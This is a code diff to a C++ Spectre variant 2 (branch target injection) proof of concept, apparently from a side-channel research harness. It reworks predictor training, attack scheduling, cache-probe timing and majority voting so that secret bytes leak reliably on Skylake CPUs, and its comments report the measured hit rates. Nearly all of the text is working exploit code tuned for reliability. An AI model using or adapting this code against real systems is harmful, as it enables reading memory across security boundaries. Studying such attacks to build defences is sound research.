@@ -9,6 +9,7 @@
 #include "poc.h"
 extern "C" {
   uint64_t memory_access(void *target);
+  uint64_t memory_access_lf(void *target);
   void branch_predictor(uint64_t relative_target,
                         void *basepos,
                         uint64_t *comparer,
@@ -68,44 +69,85 @@ void bounds_check_bypass(const void *target_address) {
 
 void do_nothing(uint8_t*, uint8_t*) {}
 
-int branch_target_injection(const void *target_address, int offset, unsigned max_trials) {
-  // printf("spectre variant2\n");
-  uint8_t train_and_attack[6] = {};
-  train_and_attack[5] = 1;
+/* Skylake's indirect predictor is (IP, branch-history) keyed and saturating.
+ * The upstream 5-train-1-attack shape also selected targets with data-
+ * dependent ternaries, so the attack call ran a different branch path and
+ * queried an unpoisoned entry: ~1 fire per 3000-9000 trials (diag_v2.cpp,
+ * mode 0), which is why the LLMSC original loops forever. Changes, all
+ * measured with diag_v2.cpp on idle and PMI-armed cores:
+ *   - every slot picks target/array via table loads, so all slots execute
+ *     an identical instruction path and the attack call's history matches
+ *     the trained entry;
+ *   - T0_PASSES training passes precede the first attack and short
+ *     REFRESH_PASSES re-saturate the entry between consecutive attacks;
+ *     ATTACKS_PER_TRIAL attacks share one flush+scan. Consecutive attacks
+ *     fire independently: ~11% each, ~0.6 per trial, 0 noise hits in every
+ *     measurement, and every observed hit was the correct byte.
+ * The byte value is the majority over all hits in the per-byte budget;
+ * no hits -> unresolved.
+ * The probe scan uses memory_access_lf (01.asm): lfence+rdtsc pairs,
+ * ~2.5x cheaper than the upstream rdtscp-serialized reads, so the ~2000-
+ * sample budget (collect_pocs.py) buys ~40+ hits per byte. */
+#define T0_PASSES 48
+#define REFRESH_PASSES 4
+#define ATTACKS_PER_TRIAL 8
+#define SLOTS 6
+#define MAX_PASSES (T0_PASSES + (ATTACKS_PER_TRIAL - 1) * (REFRESH_PASSES + 1) + 1)
+static void (*const PROCS[2])(uint8_t *, uint8_t *) = {touch_and_break, do_nothing};
+static uint8_t *const ARRS[2] = {fake_probe, probe};
 
-  uint8_t original_prologue = *reinterpret_cast<uint8_t*>(touch_and_break);
+int branch_target_injection(const void *target_address, int offset, unsigned max_trials) {
   void (*target_proc)(uint8_t*, uint8_t*) = nullptr;
   void *call_destination = reinterpret_cast<void*>(&target_proc);
-  uint64_t  calltime;
-      unsigned int mix_i=0, junk;
-  register uint64_t time1, time2;
-  volatile uint8_t * addr;
+
+  uint8_t sched[MAX_PASSES * SLOTS];
+  memset(sched, 0, sizeof(sched));
+  unsigned passes = 0;
+  for (unsigned p = 0; p < T0_PASSES; ++p)
+    ++passes;
+  for (unsigned g = 0; g < ATTACKS_PER_TRIAL; ++g) {
+    sched[passes * SLOTS + (SLOTS - 1)] = 1;	/* the attack slot */
+    ++passes;
+    if (g + 1 < ATTACKS_PER_TRIAL)
+      for (unsigned p = 0; p < REFRESH_PASSES; ++p)
+        ++passes;
+  }
+
+  unsigned hit_count[probe_lines] = {0};
 
   for (unsigned trial = 0; trial < max_trials; ++trial) {
-    // printf("trial #%d\n",trial);
     for (int i = 0; i < probe_lines; i++){
         _mm_clflush(&probe[i * 4096]);
     }
 
-    for (auto x : train_and_attack) {
-      target_proc = x ? do_nothing : touch_and_break;
-      array = x ? probe : fake_probe;
-      calltime=indirect_call(call_destination, target_address, array);
+    for (unsigned pass = 0; pass < passes; ++pass) {
+      for (int x = 0; x < SLOTS; ++x) {
+        int a = sched[pass * SLOTS + x];
+        target_proc = PROCS[a];
+        array = ARRS[a];
+        indirect_call(call_destination, target_address, array);
+      }
     }
-  for (int i = 0; i < probe_lines; i++){
-      mix_i = ((i * 167) + 13) & 255;
-      tat[mix_i] = memory_access(&probe[mix_i * 4096]);
+
+    for (int i = 0; i < probe_lines; i++){
+      int mix_i = ((i * 167) + 13) & 255;
+      tat[mix_i] = memory_access_lf(&probe[mix_i * 4096]);
     }
     int idx_min = 1;
     for (int i = 1; i < probe_lines; ++i)
       if (tat[i] < tat[idx_min]) idx_min = i;
-    //printf("%d\n", calltime);
     if (tat[idx_min] < 100) {
+      hit_count[idx_min]++;
       if (idx_min == (unsigned char)TheAnswer[offset])
         successcnt++;
-      return idx_min;
     }
   }
+
+  int best = -1;
+  for (int i = 0; i < probe_lines; ++i)
+    if (best < 0 || hit_count[i] > hit_count[best]) best = i;
+  if (hit_count[best] > 0)
+    return best;
   return -1;
 }
 
